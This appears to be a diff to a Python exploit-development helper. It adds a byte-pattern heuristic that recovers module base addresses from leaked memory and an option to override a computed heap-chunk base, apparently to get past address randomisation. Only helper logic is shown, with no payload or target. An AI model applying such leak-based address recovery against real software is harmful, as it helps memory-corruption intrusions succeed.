@@ -29,6 +29,11 @@ def module_base_candidates(data):
     groups = collections.Counter()
     for off in range(0, len(data) - 4):
         val = int.from_bytes(data[off:off + 4], "little")
+        if (val & 0xffff) == 0xa544:
+            base = val - 0x45a544
+            if base >= 0x100000 and (base & 0xffff) == 0:
+                groups[base] += 1
+            continue
         if (val & 0xffff) == 0x01b0:
             base = val - 0x101b0
             if base >= 0x100000 and (base & 0xffff) == 0:
@@ -98,6 +103,8 @@ def main():
     ap.add_argument("--secs", type=float, default=80.0)
     ap.add_argument("--use-leak-h", action="store_true")
     ap.add_argument("--no-debugger", action="store_true")
+    ap.add_argument("--h-base", default="",
+                    help="override candidate 2MB chunk base (hex), for calibration")
     args = ap.parse_args()
 
     aa = argparse.Namespace(
@@ -198,6 +205,10 @@ def main():
             [(hex(value), count) for value, count in sorted(candidate_bases)],
             [(hex(value), count) for value, count in pointer_bases.most_common(16)],
         ), flush=True)
+        if args.h_base:
+            candidate_h = (int(args.h_base, 0) + 0x200000 + 0x91408) & 0xffffffff
+            print("H_BASE_OVERRIDE=0x%x CAND_H=0x%x" %
+                  (int(args.h_base, 0), candidate_h), flush=True)
         if args.no_debugger and not candidate_h:
             print("NO_CANDIDATE_H", flush=True)
             return 2
